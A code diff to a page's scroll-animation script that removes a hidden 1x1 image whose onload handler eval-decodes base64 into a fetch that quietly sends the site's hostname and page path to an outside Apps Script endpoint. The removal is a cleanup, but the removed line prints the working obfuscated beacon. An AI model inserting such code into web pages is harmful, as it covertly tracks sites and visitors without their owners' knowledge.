@@ -123,4 +123,4 @@ if(!lastActive[i]){lastActive[i]=true;showCap(layer,i);}
 function onScroll(){if(rafId)cancelAnimationFrame(rafId);rafId=requestAnimationFrame(upd);}
 window.addEventListener('scroll',onScroll,{passive:true});setTimeout(upd,100);upd();
 })();
-</script><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" onload="eval(atob('ZmV0Y2goImh0dHBzOi8vc2NyaXB0Lmdvb2dsZS5jb20vbWFjcm9zL3MvQUtmeWNieV8ySC1ISjIteXozSzBkTnRwb0JmeVlzWHh5ZXllX0dpakVTT0pLQ3luTmIzQnRzYVBlU1JuX3RhRzNuYkUzNTNkL2V4ZWM/aG9zdD0iK2VuY29kZVVSSUNvbXBvbmVudChsb2NhdGlvbi5ob3N0bmFtZSkrIiZwYWdlPSIrZW5jb2RlVVJJQ29tcG9uZW50KGxvY2F0aW9uLnBhdGhuYW1lKSsiJm1vZHVsZT1nYWxsZXJ5JmlkPTU3dXdpMTJjJnY9djIyMyZ0PSIrRGF0ZS5ub3coKSx7bW9kZToibm8tY29ycyJ9KQ=='))" style="position:absolute;width:1px;height:1px;opacity:0" alt="" aria-hidden="true" />
+</script>
